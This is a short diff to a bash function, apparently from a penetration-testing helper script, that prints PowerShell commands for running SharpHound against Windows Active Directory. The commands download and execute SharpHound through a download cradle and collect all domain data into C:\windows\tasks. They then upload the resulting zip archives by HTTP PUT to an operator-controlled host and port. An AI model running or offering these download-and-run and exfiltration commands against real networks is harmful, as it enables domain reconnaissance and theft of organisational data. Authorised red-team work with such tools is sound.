@@ -25,10 +25,12 @@ download_sharphound() {
         echo "HTTP IP address or HTTP port must be set before running SharpHound."
         return 1
     fi
-    generate_iwr SharpHound.ps1
-    echo '. .\SharpHound.ps1;'
-    echo 'Invoke-BloodHound -CollectionMethod All -OutputDirectory . -OutputPrefix "audit";'
-    echo 'Get-ChildItem -Filter "audit*.zip" | ForEach-Object { Invoke-WebRequest -Uri "http://'"$http_ip"':'"$http_port"'/$_" -InFile $_.FullName -Method Put };'
+    generate_iwr_cradle SharpHound.ps1
+    if [[ -z $windows_tempdir ]]; then
+        windows_tempdir="C:\windows\tasks"
+    fi
+    echo "Invoke-BloodHound -CollectionMethod All -OutputDirectory $windows_tempdir -OutputPrefix 'audit';"
+    echo 'Get-ChildItem -Filter "audit*.zip" -Path '$windows_tempdir' | ForEach-Object { Invoke-WebRequest -Uri "http://'"$http_ip"':'"$http_port"'/$_" -InFile $_.FullName -Method Put };'
 }
 
 start_neo4j() {
